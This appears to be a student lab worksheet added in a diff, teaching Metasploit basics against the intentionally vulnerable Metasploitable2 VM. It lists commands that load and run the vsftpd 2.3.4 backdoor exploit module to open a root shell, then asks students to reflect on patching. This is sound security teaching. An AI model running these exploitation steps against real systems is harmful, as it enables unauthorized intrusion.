@@ -1,0 +1,46 @@
+Practical 04 – Metasploit Basics
+1.Open your virtualization software (VirtualBox/VMware).
+2. Import and start the vulnerable VM:
+  a. Download and run Metasploitable2.
+  b. Start your attacker machine (Kali Linux).
+
+3. Check network connectivity between both VMs.
+  a. Open Terminal in Kali Linux.
+  b. Run the following command:
+    ping <Metasploitable_IP>
+
+4. Find the target IP address.
+  a. In Metasploitable2 terminal, run:
+    ifconfig
+
+5. Start the Metasploit Framework console.
+  a. In Kali Terminal, run:
+    msfconsole
+
+6. Search for a vulnerability module.
+  a. Run:
+    search vsftpd
+
+7. Select the exploit module.
+  a. Run:
+    use exploit/unix/ftp/vsftpd_234_backdoor
+
+8. Set the target IP address.
+  a. Run:
+    set RHOSTS <Metasploitable_IP>
+
+9. Execute the exploit.
+  a. Run:
+    exploit
+
+10. If successful, a shell session will open.
+  a. Verify access using:
+    whoami
+
+11. Exit the session safely.
+  a. Run:
+    exit
+12. Observe and document:
+  a. Vulnerability exploited.
+  b. Steps involved in exploitation.
+  c. Importance of patching vulnerable services.
